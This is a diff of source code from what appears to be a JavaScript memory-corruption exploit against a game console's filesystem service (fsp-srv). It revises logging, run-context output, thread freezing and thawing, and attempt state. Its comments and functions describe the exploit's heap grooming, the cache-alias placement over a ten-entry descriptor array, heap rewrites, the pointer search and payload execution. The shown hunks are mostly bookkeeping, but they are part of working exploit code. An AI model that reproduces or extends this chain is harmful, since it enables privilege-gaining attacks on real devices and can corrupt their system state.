+        settings.push("blind-resweep=" + config.BLIND_RESWEEP_ATTEMPTS);
     }
 
     if (Array.isArray(config.guardDelays) && config.guardDelays.length) {
@@ -2156,10 +2271,14 @@ function formatRunContext(config) {
             .map((delay) => Math.round(Number(delay) / 1000) + "µs").join(","));
     }
 
-    settings.push("groom=" + (config.GROOM_FILL_BLOCKS || 0));
+    if (config.REGIME_GATE_ENABLED === true && Number.isInteger(config.REGIME_TARGET_C3)) {
+        const maxCycles = Number.isInteger(config.REGIME_DRAIN_MAX_CYCLES)
+            ? config.REGIME_DRAIN_MAX_CYCLES : 0;
 
-    if (config.TRACE_GROUP_CYCLE === true) {
-        settings.push("group-trace=on");
+        settings.push("regime-gate=target 0x" + config.REGIME_TARGET_C3.toString(16) +
+            " · max " + maxCycles + " cycles");
+    } else {
+        settings.push("regime-gate=off");
     }
 
     return ["Run: " + intent, "Settings: " + settings.join(" · ")];
@@ -2175,18 +2294,22 @@ function createCandidateStorageMessage(candidate) {
     const primePending = candidate?.candidateReadPending === true;
 
     if (!candidate?.candidateHandle || (!candidate?.primeHex && !primePending)) {
-        return "Candidate storage is unavailable.";
+        const reason = candidate?.failureReason
+            ? " (" + candidate.failureReason.replace(/-/g, " ") + ")" : "";
+
+        return "Candidate storage is unavailable" + reason + ".";
     }
 
     if (primePending) {
-        return "CANDIDATE STORAGE IS READY (read deferred to the first copy wave)";
+        return "Candidate storage is ready (read deferred to the first copy wave).";
     }
 
     if (candidate.failureReason) {
-        return "Candidate storage verification failed.";
+        return "Candidate storage verification failed (" +
+            candidate.failureReason.replace(/-/g, " ") + ").";
     }
 
-    return "CANDIDATE STORAGE IS READY";
+    return "Candidate storage is ready.";
 }
 
 /** Resources the address scan reads back, gathered once and passed to both the copy and the analysis bags. */
@@ -2279,11 +2402,100 @@ async function logHeapStateBeforeAlias(ctx) {
     }
 
     ctx.attemptState.aliasEntryState = counters || null;
-    await log("Heap before memory alias: counter5=" + formatHeapCounter(counter5) +
-        "; delta-vs-attempt-start=" + formatHeapDelta(delta) +
-        "; state=" + formatHeapCounter(heapCounterAt(counters, 3)) +
-        "; c4=" + formatHeapCounter(heapCounterAt(counters, 4)) +
-        "; c9=" + formatHeapCounter(heapCounterAt(counters, 9)));
+
+    if (isVerboseLogging()) {
+        await logMilestone("Heap before memory alias: counter5=" + formatHeapCounter(counter5) +
+            "; delta-vs-attempt-start=" + formatHeapDelta(delta) +
+            "; state=" + formatHeapCounter(heapCounterAt(counters, 3)) +
+            "; c4=" + formatHeapCounter(heapCounterAt(counters, 4)) +
+            "; c9=" + formatHeapCounter(heapCounterAt(counters, 9)));
+    }
+}
+
+/**
+ * Pause the game's threads for the critical phase when the config asks for it.
+ *
+ * The freeze lands after the alias-entry counters are read and before the first copy wave, so the
+ * gate that refuses a wide-open heap still measures a running game. The paused handles live on
+ * the attempt state because cleanup runs from there and a thread left paused keeps its lock.
+ */
+async function applyThreadFreeze(ctx) {
+    if (ctx.config.FREEZE_GAME_THREADS !== true) {
+        return;
+    }
+
+    const freeze = freezeGameThreads();
+
+    if (!freeze.ok) {
+        await log("FREEZE: skipped (" + freeze.error + "); the game keeps running.");
+        return;
+    }
+
+    ctx.attemptState.frozenThreads = freeze.paused;
+    ctx.attemptState.threadFreezeNodes = freeze.nodes;
+
+    const busyCount = freeze.refused.filter((entry) => isUnpausableActivityResult(entry.rc)).length;
+
+    await log("FREEZE: " + freeze.paused.length + " of " + freeze.nodes + " game threads paused, " +
+        freeze.refused.length + " refused (" + busyCount + " busy: the caller and the refractory worker) · " +
+        "thaw after " + ctx.config.FREEZE_THAW_AFTER + ".");
+
+    if (freeze.refused.length) {
+        if (isVerboseLogging()) {
+            await verboseLog("FREEZE refusals: " + freeze.refused.map((entry) =>
+                "handle=0x" + entry.handle.toString(16) + "/prio=" + entry.priority + "/rc=0x" +
+                entry.rc.toString(16)).join(" · "));
+        }
+    }
+}
+
+/**
+ * Give back the class-2 pages the alias phase held.
+ *
+ * They stay held past the alias on purpose: the address-header copies that run during discovery
+ * write into the same descriptor array and must see the geometry the marker offset was calibrated
+ * on (ALIAS-46). Idempotent, and called from the attempt cleanup as well.
+ */
+async function releaseHeldClassPages(attemptState, reason) {
+    const held = attemptState?.classPageBursts;
+
+    if (!held || !Array.isArray(held.bursts) || !held.bursts.length) {
+        return;
+    }
+
+    const released = releaseClassPageBursts(held.bursts, held.pktBuf);
+
+    attemptState.classPageBursts = null;
+
+    await log("CLASS PAGE: " + released.released + " held page(s) released after " + reason +
+        (released.transports.some((transport) => transport !== 0)
+            ? " · close=0x" + released.transports.map((code) => code.toString(16)).join(",") : "") + ".");
+}
+
+/**
+ * Put every thread the freeze paused back to Runnable. Symmetry is mandatory and idempotent: the
+ * attempt loop calls this from its cleanup path as well.
+ */
+async function thawThreadFreeze(attemptState, reason) {
+    const paused = attemptState?.frozenThreads;
+
+    if (!Array.isArray(paused) || !paused.length) {
+        return;
+    }
+
+    attemptState.frozenThreads = null;
+
+    const thaw = resumeGameThreads(paused);
+
+    await log("THAW: " + thaw.resumed.length + " of " + paused.length + " game threads resumed after " +
+        reason + (thaw.ok ? "." : "; " + thaw.failed.length + " refused."));
+
+    if (!thaw.ok) {
+        if (isVerboseLogging()) {
+            await verboseLog("THAW refusals: " + thaw.failed.map((entry) =>
+                "handle=0x" + entry.handle.toString(16) + "/rc=0x" + entry.rc.toString(16)).join(" · "));
+        }
+    }
 }
 
 function formatHeapDelta(delta) {
@@ -2319,7 +2531,13 @@ async function confirmAliasReadback(ctx, alias) {
     ctx.attemptState.aliasReadbackMiss = readback.miss ?? null;
     ctx.attemptState.aliasLandingSlot = readback.slot ?? null;
     ctx.attemptState.aliasProbe = {afterCopy: readback.state};
-    await verboseLog(formatAliasReadbackDetails(readback, ctx.addressCopy?.markerOffset));
+
+    /* Normal mode prints the verdict alone; the verbose line keeps the bytes, slots and miss. */
+    if (isVerboseLogging()) {
+        await logMilestone(formatAliasReadbackDetails(readback, ctx.addressCopy?.markerOffset));
+    } else {
+        await logMilestone(formatAliasReadbackVerdict(readback));
+    }
 
     if (readback.state === "aliased") {
         return true;
@@ -2340,75 +2558,10 @@ async function confirmAliasReadback(ctx, alias) {
     });
 
     ctx.attemptState.aliasPrefixProbe = prefixProbe;
-    await log(formatAliasPrefixProbe(prefixProbe));
 
-    /*
-     * The held drains keep readable arrays through the copy, so a landing that missed the
-     * candidate still has two pages it can be seen through. Hunt the header through each
-     * held handle before the attempt retires: a hit names the carved neighbor the copy
-     * landed in, which turns the displaced miss into a readable, calibratable placement,
-     * and a miss on every handle bounds the landing zone to heap no readable entry covers.
-     * A copy that rewrote an unprimed slot can abort fsp-srv inside this hunt under the
-     * range-scan descriptor model, and a log that stops right after a hunt line is that
-     * signature, not a lost diagnostic.
-     */
-    const drainStorages = ctx.handles.drainStorages || [];
-
-    if (!Array.isArray(ctx.attemptState.drainPrefixProbes)) {
-        ctx.attemptState.drainPrefixProbes = [];
+    if (isVerboseLogging()) {
+        await verboseLog(formatAliasPrefixProbe(prefixProbe));
     }
-
-    for (let drainIndex = 0; drainIndex < drainStorages.length; drainIndex++) {
-        const drainHandle = drainStorages[drainIndex];
-
-        if (!drainHandle) {
-            continue;
-        }
-
-        await log("DRAIN PREFIX PROBE: hunting the copy header through held drain " +
-            (drainIndex + 1) + " of " + drainStorages.length + ".");
-
-        const drainProbe = ctx.helpers.findCacheAliasPrefix({
-            blocks: ctx.config.DRAIN_PROBE_BLOCKS,
-            candidateHandle: drainHandle,
-            config: ctx.config
-        });
-
-        ctx.attemptState.drainPrefixProbes.push(drainProbe);
-        await log(formatAliasPrefixProbe(drainProbe, "DRAIN PREFIX"));
-    }
-
-    /*
-     * Both held drains read the same offsets of the same storage through distinct arrays, so
-     * untouched entries return identical file bytes on every compared block. The differential
-     * hunts the effect of a rewrite rather than the 18-byte signature: a divergence means one
-     * read was served from a rewritten entry, wherever the header itself sits. The candidate
-     * joins over its shorter window, because its primed slots cover the first ten blocks.
-     */
-    const drainProbes = ctx.attemptState.drainPrefixProbes;
-
-    if (drainProbes.length >= 2) {
-        const drainDifferential = ctx.helpers.firstDigestMismatch(drainProbes[0], drainProbes[1]);
-        const candidateDifferential = ctx.helpers.firstDigestMismatch(prefixProbe, drainProbes[0],
-                                                                      prefixProbe.digests ? prefixProbe.digests.length : 0);
-
-        ctx.attemptState.drainDifferential = {drains: drainDifferential, candidate: candidateDifferential};
-
-        if (drainDifferential.mismatchBlock !== null) {
-            await log("DRAIN DIFFERENTIAL: mismatch · the held drains diverge at block " +
-                drainDifferential.mismatchBlock + " · a rewritten entry served one of them.");
-        } else if (candidateDifferential.mismatchBlock !== null) {
-            await log("DRAIN DIFFERENTIAL: mismatch · candidate and drain-1 diverge at block " +
-                candidateDifferential.mismatchBlock + " · a rewritten entry served one of them.");
-        } else {
-            await log("DRAIN DIFFERENTIAL: identical · drains over " + drainDifferential.compared +
-                " blocks · candidate over " + candidateDifferential.compared + " blocks.");
-        }
-    }
-
-    await log("Cache alias readback is " + readback.state +
-        formatLandingSuffix(readback, ctx.addressCopy?.markerOffset) +
-        "; memory search is skipped.");
 
     await stopWithCleanup(ctx, {
         reason: "Cache copy waves completed, but candidate readback did not confirm the alias.",
@@ -2422,14 +2575,10 @@ async function confirmAliasReadback(ctx, alias) {
 /**
  * Re-read slot 0 of the cache array, one descriptor at a time.
  *
- * The alias lives in one descriptor of a ten-entry array indexed by `(offset >> 14) % 10`,
- * so any later read that lands in the same bucket overwrites it. The search phase opens
- * seven storages and captures 2 MiB before it looks for the pointer changes, and a blind
- * sweep looks exactly like a copy that never landed. Read back at each step so the two
- * stay distinguishable.
- *
- * Reading the same bucket again cannot evict the entry it is watching, so the probe does
- * not disturb what it measures.
+ * The alias lives in one descriptor of a ten-entry array indexed by `(offset >> 14) % 10`, so a
+ * later read in the same bucket overwrites it, and a blind sweep looks exactly like a copy that
+ * never landed. Read back at each step so the two stay distinguishable. Reading the same bucket
+ * again cannot evict the entry it is watching.
  */
 function probeAliasSlotZero(ctx) {
     const readback = ctx.helpers.inspectCandidateCacheAlias(ctx.handles.candidateHandle, {
@@ -2464,7 +2613,9 @@ async function logStorageAliasCrossRead(ctx) {
 
     ctx.attemptState.storageAliasCrossRead = cross.state;
 
-    await log(formatAliasCrossReadDetails(cross));
+    if (isVerboseLogging()) {
+        await verboseLog(formatAliasCrossReadDetails(cross));
+    }
 }
 
 function formatAliasCrossReadDetails(cross) {
@@ -2488,9 +2639,14 @@ function formatBaselineFailureDetails(baseline) {
 
 async function logPointerSearchVerdict(release) {
     if (!release?.ok) {
-        await log("Memory search failed.");
-        await verboseLog("Memory search stopped: " +
-            (release?.stopReason || "unknown") + ".");
+        await log("Memory search failed (" +
+            (release?.stopReason || "unknown").replace(/-/g, " ") + ").");
+
+        if (isVerboseLogging()) {
+            await verboseLog("Memory search stopped: " +
+                (release?.stopReason || "unknown") + ".");
+        }
+
         return;
     }
 
@@ -2501,12 +2657,19 @@ async function logPointerSearchVerdict(release) {
 
     if (!release.pointerCandidates.length) {
         await log("No memory candidates were found.");
-        await verboseLog(formatMemorySearchDetails(release));
+
+        if (isVerboseLogging()) {
+            await verboseLog(formatMemorySearchDetails(release));
+        }
+
         return;
     }
 
     await log("Memory candidates found.");
-    await verboseLog(formatMemoryCandidateSummary(release));
+
+    if (isVerboseLogging()) {
+        await verboseLog(formatMemoryCandidateSummary(release));
+    }
 }
 
 /** Every field the promotion step reads has to be present and already proven. */
@@ -2591,6 +2754,22 @@ function createPermissionMessage(permissionProven) {
     return "User storage access was not verified.";
 }
 
+/**
+ * Name the burst count that produced the alias, on the closing line.
+ *
+ * A hit with `B` pages held needs `Z = B + 2` free pages under the descriptor array, so the count
+ * on the line the operator reads is the one reading of the run size the payload gets.
+ */
+function formatBurstNote(attemptState) {
+    const burst = attemptState?.burstPages;
+
+    if (!Number.isSafeInteger(burst) || burst < 0) {
+        return "";
+    }
+
+    return " (" + burst + (burst === 1 ? " burst)" : " bursts)");
+}
+
 // ----- Attempt support helpers -----
 
 /** Initialize the result object that payload execution, cleanup and the retry policy all read. */
@@ -2601,7 +2780,13 @@ function createAttemptState() {
         triggerDelayUs: null,
         aliasAttempted: false,
         aliasStepsCompleted: 0,
+        aliasStepsExpected: 0,
+        doseWaves: 0,
+        doseFullWaves: 0,
         aliasFailureCause: null,
+        frozenThreads: null,
+        classPageBursts: null,
+        threadFreezeNodes: 0,
         storageAliasCrossRead: null,
         pinWaves: 0,
         pinStateAfter: null,
@@ -2611,6 +2796,12 @@ function createAttemptState() {
         aliasReadbackState: null,
         aliasReadbackMiss: null,
         aliasLandingSlot: null,
+        addressAttempted: false,
+        addressQualified: false,
+        addressFailureReason: null,
+        searchBlind: false,
+        replayIndex: 0,
+        replayTotal: 0,
         shotRung: null,
         permissionProven: false,
         prePromotionVerified: false,
@@ -2641,9 +2832,8 @@ function createAttemptState() {
 }
 
 /**
- * Release the tracked buffers only once the workers have stopped and no retained
- * endpoint can still read them. A failed handle close or a failed scratch cleanup
- * does not mean the buffers are still in use.
+ * Release the tracked buffers only once the workers have stopped and no retained endpoint can
+ * still read them.
  */
 function releaseTrackedAttemptMemory(attemptState, tracker, trackingEnded) {
     let nativeMemory = {ok: false, attempted: tracker.length,
@@ -2670,45 +2860,7 @@ async function logSafeRestartStatus(result) {
         return;
     }
 
-    await log("STATE IS SAFE TO RESTART (no dirty entry remains) - a normal shutdown is not forced to a hard reboot, but the hard reboot remains the lowest-risk exit and is advised before the next run.");
-}
-
-/** Summarize direct alias readback verdicts for a diagnostic bench. */
-function formatDirectAliasSummary(totals) {
-    if (!totals.aliasAttempts) {
-        return "DIRECT ALIAS SUMMARY: no alias attempt ran the copy waves.";
-    }
-
-    const readbackAttempts = totals.aliasConfirmed + totals.aliasOriginal +
-        totals.aliasDisplaced + totals.aliasReadbackFailed;
-    const noReadback = totals.aliasAttempts - readbackAttempts;
-    let rate = "n/a";
-
-    if (readbackAttempts > 0) {
-        rate = (100 * totals.aliasConfirmed / readbackAttempts).toFixed(1) + "%";
-    }
-
-    return "DIRECT ALIAS SUMMARY: aliased=" + totals.aliasConfirmed +
-        " original=" + totals.aliasOriginal +
-        " displaced=" + totals.aliasDisplaced +
-        " uncertain=" + totals.aliasReadbackFailed +
-        " no-readback=" + noReadback + " rate=" + rate +
-        " (" + totals.aliasConfirmed + "/" + readbackAttempts + " readbacks)." +
-        formatWaveTotals(totals);
-}
-
-/** Cost recap: what the pin phase and the copy plan spent, so one run answers "at what price". */
-function formatWaveTotals(totals) {
-    if (!totals.wavesAttempts) {
-        return "";
-    }
-
-    const total = totals.wavesPin + totals.wavesCopy;
-    const perAttempt = (total / totals.wavesAttempts).toFixed(1);
-
-    return "\nWAVES: attempts=" + totals.wavesAttempts + " · setup=" + totals.wavesPin +
-        " · copies=" + totals.wavesCopy + " · total=" + total +
-        " · " + perAttempt + " per attempt";
+    await logMilestone("STATE IS SAFE TO RESTART (no dirty entry remains) - a normal shutdown is not forced to a hard reboot, but the hard reboot remains the lowest-risk exit and is advised before the next run.");
 }
 
 async function beginCleanupLog(attemptState) {
@@ -2722,7 +2874,7 @@ async function beginCleanupLog(attemptState) {
 
 /** Forward the short progress lines the address phase asks for, and nothing else. */
 function reportAddressProgress(message) {
-    if (typeof message !== "string") {
+    if (!isVerboseLogging() || typeof message !== "string") {
         return Promise.resolve();
     }
 
@@ -2824,12 +2976,10 @@ function createAttemptStatusMessage(attemptState, executionError, trackingEnded)
     if (isSafeToRestartAfterFailure(attemptState, executionError)) {
 
         /*
-         * A clean cache entry avoids the dirty-flush hazard, but it says nothing
-         * about visibility. Only a read through a fresh storage handle shows that
-         * later callers no longer see the alias. The verdict grants a permission,
-         * not a requirement: no known hazard forces the hard reboot now, but the
-         * hard reboot bypasses the shutdown flush entirely and the next run
-         * needs a fresh heap anyway.
+         * A clean cache entry avoids the dirty-flush hazard, but only a read through a fresh
+         * storage handle shows that later callers no longer see the alias. The verdict grants a
+         * permission, not a requirement: no known hazard forces the hard reboot now, but the hard
+         * reboot bypasses the shutdown flush and the next run needs a fresh heap anyway.
          */
         return "STATE IS SAFE TO RESTART (no dirty entry remains) - a normal shutdown is not forced to a hard reboot, but the hard reboot remains the lowest-risk exit and is advised before the next run.";
     }
@@ -2839,10 +2989,7 @@ function createAttemptStatusMessage(attemptState, executionError, trackingEnded)
         return null;
     }
 
-    /*
-     * No safe verdict covers this state. The explicit unknown-state instruction
-     * stays, so the user always gets a recovery action to follow.
-     */
+    /* No safe verdict covers this state, so keep the explicit recovery instruction. */
     return "STATE IS UNKNOWN - hard reboot now (hold Power for 15 seconds).";
 }
 
